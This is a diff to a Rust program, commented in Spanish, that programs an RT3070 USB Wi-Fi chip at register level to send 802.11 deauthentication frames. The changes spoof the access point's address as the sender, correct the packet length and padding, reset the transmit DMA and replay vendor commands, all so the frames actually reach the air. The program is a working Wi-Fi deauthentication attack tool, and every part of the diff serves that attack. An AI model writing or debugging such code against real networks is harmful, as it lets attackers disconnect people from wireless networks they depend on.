@@ -42,12 +42,16 @@ fn main() {
     let h = open_rt3070().expect("abrir RT3070 (usa rt3070_init antes)");
 
     // MAC/BSSID del transmisor (direcciones corregidas)
-    let dw0: u32 = u32::from_le_bytes(src[0..4].try_into().unwrap());
-    let dw1: u32 = 0x0000_0000 | (src[4] as u32) | ((src[5] as u32) << 8);
-    reg_write(&h, MAC_ADDR_DW0, dw0).unwrap();
-    reg_write(&h, MAC_ADDR_DW1, dw1).unwrap();
-    reg_write(&h, MAC_BSSID_DW0, dw0).unwrap();
-    reg_write(&h, MAC_BSSID_DW1, dw1).unwrap();
+    // FIX 2026-11-28b: el frame de deauth lleva SA = AP (spoof). El registro
+    // MAC_ADDR de la tarjeta debe coincidir con esa SA o el MAC puede filtrar
+    // el frame antes de transmitirlo (TXDONE=true pero 0 frames en el aire).
+    let bw0: u32 = u32::from_le_bytes(bssid[0..4].try_into().unwrap());
+    let bw1: u32 = 0x0000_0000 | (bssid[4] as u32) | ((bssid[5] as u32) << 8);
+    reg_write(&h, MAC_ADDR_DW0, bw0).unwrap();
+    reg_write(&h, MAC_ADDR_DW1, bw1).unwrap();
+    reg_write(&h, MAC_BSSID_DW0, bw0).unwrap();
+    reg_write(&h, MAC_BSSID_DW1, bw1).unwrap();
+    let _ = src; // se mantiene solo para firma del comando; SA real = AP
 
     // Reconfigurar canal (RF real) + PA
     if let Err(e) = config_channel_rt3070(&h, chan) { println!("⚠️ canal: {e:?}"); }
@@ -64,31 +68,49 @@ fn main() {
     f.extend_from_slice(&[0x00, 0x00]); // seq
     f.extend_from_slice(&reason.to_le_bytes());
 
-    // TXWI real (CCK 1Mbps, len en TXWI_W1, PACKETID=1 → feedback TX_STA_FIFO)
+    // FIX 2026-11-28: rt2800usb_write_tx_desc() pone
+    //   TXINFO_W0_USB_DMA_TX_PKT_LEN = roundup(skb->len,4) - TXINFO_DESC_SIZE
+    // es decir SOLO TXWI+802.11+pad, SIN los 4 bytes de TXINFO. Además
+    // rt2800usb_get_tx_data_len() añade 4 bytes de USB end-pad al transfer.
+    // Antes: total = 4+20+frame (4 de más) y sin end-pad → el chip aceptaba
+    // 2 paquetes y luego daba ERR Timeout, sin TXDONE ni salida al aire.
     let txwi = txwi_bytes(f.len() as u16, false, 1);
-    let total = (4 + 20 + f.len()) as u16;
-    // TXINFO igual que tx.rs: PKT_LEN | WIV | QSEL=2
-    let info_w0: u32 = ((total as u32) & 0xFFFF) | (1 << 24) | (2 << 25);
-    let mut txinfo = [0u8; 4];
-    txinfo[0..4].copy_from_slice(&info_w0.to_le_bytes());
-
+    let mut payload = Vec::new();
+    payload.extend_from_slice(&txwi);
+    payload.extend_from_slice(&f);
+    while payload.len() % 4 != 0 { payload.push(0); } // L2/802.11 pad
+    let total = payload.len() as u16;                 // PKT_LEN (sin TXINFO)
+    let info_w0: u32 = (total as u32) | (1 << 24) | (2 << 25); // WIV=1, QSEL=2
     let mut frame = Vec::new();
-    frame.extend_from_slice(&txinfo);
-    frame.extend_from_slice(&txwi);
-    frame.extend_from_slice(&f);
-    while frame.len() % 4 != 0 { frame.push(0); } // USB end pad
+    frame.extend_from_slice(&info_w0.to_le_bytes());   // TXINFO (4 B)
+    frame.extend_from_slice(&payload);                 // TXWI + frame + pad
+    frame.extend_from_slice(&[0u8; 4]);                // USB end-pad (4 B)
 
     println!("Deauth BSSID={} DA={} reason={} canal={} x{} delay={}ms (frame {} B, TX {} B)",
         bssid.map(|b| format!("{b:02X}")).join(":"),
         da.map(|b| format!("{b:02X}")).join(":"), reason, chan, count, delay_ms, f.len(), frame.len());
 
-    // USB DMA config con campos reales del driver
-    let _ = reg_write(&h, USB_DMA_CFG, USB_DMA_CFG_VALUE);
-    std::thread::sleep(std::time::Duration::from_millis(10));
+    // USB DMA config con campos reales del driver + reinicio de TX DMA.
+    // FIX: TX_BUSY (bit31) tras nuestro init; pulso TX_CLEAR|PHY_CLEAR y
+    // reaplicamos el valor sano MEDIDO 0x00e01418 (TX_BULK_EN|RX_BULK_EN|AGG).
+    {
+        let cur = reg_read(&h, USB_DMA_CFG).unwrap_or(0);
+        let _ = reg_write(&h, USB_DMA_CFG, (cur | 0x0008_0000 | 0x0001_0000) & !0x8000_0000);
+        std::thread::sleep(std::time::Duration::from_millis(10));
+        let _ = reg_write(&h, USB_DMA_CFG, 0x00e0_1418);
+        std::thread::sleep(std::time::Duration::from_millis(10));
+        let _ = reg_write(&h, MAC_SYS_CTRL, 0x0000_000c); // TX_EN | RX_EN
+        // RF_BLOCK_EN=1 (bit0) + PLL_PD=0 (bit1): valor vivo del vendor 0xf1.
+        let _ = rfcsr_write(&h, 1, 0xf1);
+    }
 
     const EP_TX: u8 = 0x01;
     let mut ok = 0;
     for i in 0..count {
+        // Comando MCU medido en la captura del vendor antes de cada TX.
+        let _ = reg_write16(&h, 0x308c, 0x111c); let _ = reg_write16(&h, 0x308e, 0x0001);
+        let _ = reg_write16(&h, 0x308c, 0x3e04); let _ = reg_write16(&h, 0x308e, 0x0001);
+        let _ = reg_write16(&h, 0x308c, 0x111c); let _ = reg_write16(&h, 0x308e, 0x0001);
         match h.write_bulk(EP_TX, &frame, std::time::Duration::from_millis(1000)) {
             Ok(_) => {
                 ok += 1;
